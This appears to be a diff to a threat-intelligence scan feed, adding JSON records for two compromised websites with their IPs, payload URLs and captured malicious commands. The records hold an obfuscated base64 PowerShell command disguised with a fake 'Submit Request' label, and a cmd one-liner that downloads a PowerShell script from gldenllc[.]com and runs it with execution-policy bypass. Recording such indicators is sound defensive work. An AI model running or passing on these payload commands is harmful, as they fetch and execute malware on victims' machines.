@@ -658,5 +658,44 @@
     ],
     "ReportId": "cmxo26j32159s0oml439fxy5d",
     "ScannedAt": "2026-12-15T02:04:39.154000+00:00"
+  },
+  {
+    "UrlDomain": "thetravelinggolfdiva.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://www.podbean.com/ep/pb-vyefd-1bb8efe"
+    ],
+    "IP": [
+      "160.153.0.90"
+    ],
+    "Related": [],
+    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxo41ktd15g60omlhl4rtw2b",
+    "ScannedAt": "2026-12-15T02:56:47.344000+00:00"
+  },
+  {
+    "UrlDomain": "maikelsbakery.com",
+    "DeliveryUrl": [
+      "gldenllc.com"
+    ],
+    "PayloadUrl": [
+      "https://gldenllc.com/ePU8Z"
+    ],
+    "IP": [
+      "104.21.32.1"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\"
+    ],
+    "ReportId": "cmxo3o2td15fk0omll6wvwvf2",
+    "ScannedAt": "2026-12-15T02:46:17.500000+00:00"
   }
 ]
